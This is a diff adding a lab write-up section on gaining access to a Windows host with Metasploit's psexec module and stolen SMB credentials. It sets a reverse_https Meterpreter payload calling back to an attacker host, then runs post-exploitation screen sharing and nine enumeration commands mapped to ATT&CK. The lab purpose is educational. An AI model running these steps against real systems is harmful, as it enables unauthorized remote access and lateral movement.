@@ -146,3 +146,197 @@ An attacker could disguise the modified executable as legitimate software and di
 Software obtained from untrusted or unverified sources may have been modified to contain malware, including trojans, credential stealers, ransomware, or remote-access tools. Running compromised software could result in unauthorized access, data theft, malware spreading across the network, or additional systems being compromised.
 
 Verifying digital signatures, hashes, and the software's original download source helps reduce this risk.
+
+
+# Task 3 – PsExec Access and Host Enumeration
+
+## Commands
+
+```bash
+# Configure PsExec
+msfconsole -q
+
+use exploit/windows/smb/psexec
+set RHOST 10.0.17.62
+set SMBUser champuser
+set SMBPASS <redacted>
+set PAYLOAD windows/x64/meterpreter/reverse_https
+set LHOST 10.0.17.44
+set LPORT 6666
+
+# Only if required by the target
+set SMB::ProtocolVersion 2
+
+run
+```
+
+```bash
+# Configure screen sharing from the Meterpreter session
+
+sessions <session_id>
+
+# View running processes and locate explorer.exe
+ps
+
+# Migrate into the desired process
+migrate <pid>
+
+# Background the Meterpreter session
+background
+
+use post/multi/manage/screenshare
+set SESSION <session_id>
+run
+```
+
+## Enumeration Commands
+
+### `ipconfig`
+
+**Type:** Windows shell command
+
+**What it reveals:**
+
+`ipconfig` displays the system's network configuration, including local IP addresses, subnet masks, default gateways, and other adapter information. This helps an attacker understand where the compromised machine sits on the network and what other networks may be reachable.
+
+**MITRE ATT&CK:**  
+**T1016 – System Network Configuration Discovery**
+
+---
+
+### `sysinfo`
+
+**Type:** Meterpreter built-in command
+
+**What it reveals:**
+
+`sysinfo` provides basic information about the compromised system, such as the operating system, architecture, hostname, and system environment. This can help determine which payloads or follow-on techniques are compatible with the host.
+
+**MITRE ATT&CK:**  
+**T1082 – System Information Discovery**
+
+---
+
+### `ps`
+
+**Type:** Meterpreter built-in command
+
+**What it reveals:**
+
+`ps` lists the processes currently running on the compromised system. Depending on available information, it can also help identify process owners, security software, user applications, and possible processes that could be targeted for migration.
+
+**MITRE ATT&CK:**  
+**T1057 – Process Discovery**
+
+---
+
+### `netstat -an`
+
+**Type:** Windows shell command
+
+**What it reveals:**
+
+`netstat -an` displays active network connections and listening ports using numerical IP addresses and port numbers. This can reveal services running on the host, current communications, and other systems the machine is interacting with.
+
+**MITRE ATT&CK:**  
+**T1049 – System Network Connections Discovery**
+
+---
+
+### `getuid`
+
+**Type:** Meterpreter built-in command
+
+**What it reveals:**
+
+`getuid` identifies the account context under which the Meterpreter session is currently running. This allows the attacker to determine whether the session is running as a normal user, administrator, or a highly privileged account such as `NT AUTHORITY\SYSTEM`.
+
+**MITRE ATT&CK:**  
+**T1033 – System Owner/User Discovery**
+
+---
+
+### `getprivs`
+
+**Type:** Meterpreter built-in command
+
+**What it reveals:**
+
+`getprivs` displays the Windows privileges assigned to the current access token. This can show whether the current session possesses elevated privileges that could be useful for additional actions.
+
+**MITRE ATT&CK:**
+
+There is not a direct ATT&CK Discovery technique specifically for simply listing token privileges. **T1134 – Access Token Manipulation** would only apply if the token or its privileges were actually manipulated or abused, so `getprivs` itself should not be labeled as T1134.
+
+---
+
+### `systeminfo`
+
+**Type:** Windows shell command
+
+**What it reveals:**
+
+`systeminfo` provides detailed operating system information, including the Windows version and build, architecture, installed hotfixes, boot time, and other system details. An attacker could use this information to identify the host configuration and determine whether known vulnerabilities or missing patches may be relevant.
+
+**MITRE ATT&CK:**  
+**T1082 – System Information Discovery**
+
+---
+
+### `arp -a`
+
+**Type:** Windows shell command
+
+**What it reveals:**
+
+`arp -a` displays the host's ARP cache, which maps recently resolved local-network IP addresses to MAC addresses. This can provide clues about other systems the compromised host has communicated with or discovered on the local network.
+
+**MITRE ATT&CK:**
+
+- **T1016 – System Network Configuration Discovery**
+- **T1018 – Remote System Discovery**
+
+---
+
+### `net localgroup administrators`
+
+**Type:** Windows shell command
+
+**What it reveals:**
+
+`net localgroup administrators` lists the users and groups that belong to the local Administrators group. This identifies accounts that have elevated privileges on the machine and may reveal local or domain accounts that are useful for follow-on activity.
+
+**MITRE ATT&CK:**  
+**T1069.001 – Permission Groups Discovery: Local Groups**
+
+---
+
+## Video
+
+**[Insert ninecommands.andsession.mp4 here]**
+
+## Questions
+
+### Why would you use `reverse_https` instead of `reverse_tcp`?
+
+`reverse_https` carries the Meterpreter connection over HTTPS rather than using a raw TCP connection. This provides an encrypted transport and can make the traffic resemble normal HTTPS communication more closely.
+
+It may also work better in environments where outbound web traffic is allowed while arbitrary TCP connections are restricted. However, using HTTPS does **not automatically bypass firewalls, proxies, IDS, or EDR systems**.
+
+### Why is using a non-default port important for operational security?
+
+Using a non-default port can make a service less obvious to very basic scans or tools that check only common ports. However, changing a port does not actually hide the service from a thorough port scan or modern network monitoring.
+
+For the Meterpreter connection in this lab, using port `6666` simply changes the network endpoint used for the connection; it should not be treated as a major security or evasion mechanism by itself.
+
+### Which of the 9 enumeration commands revealed the most valuable information for lateral movement and why?
+
+`net localgroup administrators` provided particularly useful information because it identifies accounts and groups with local administrator privileges on the compromised host.
+
+If a domain account appears in the local Administrators group, that information could help identify an account that may also have privileged access to other systems. However, the command alone does not prove that the same account has access elsewhere on the network.
+
+### How does the `getuid` output confirm the stolen credential attack was successful?
+
+`getuid` shows the security context of the Meterpreter session after PsExec successfully establishes access.
+
+If the session is running as `NT AUTHORITY\SYSTEM`, it confirms that the PsExec execution resulted in a highly privileged session on the target. It does **not necessarily mean that the stolen account itself was `SYSTEM`**. Instead, valid privileged credentials were used to authenticate to the target, and PsExec then created a service that executed the payload with SYSTEM privileges.
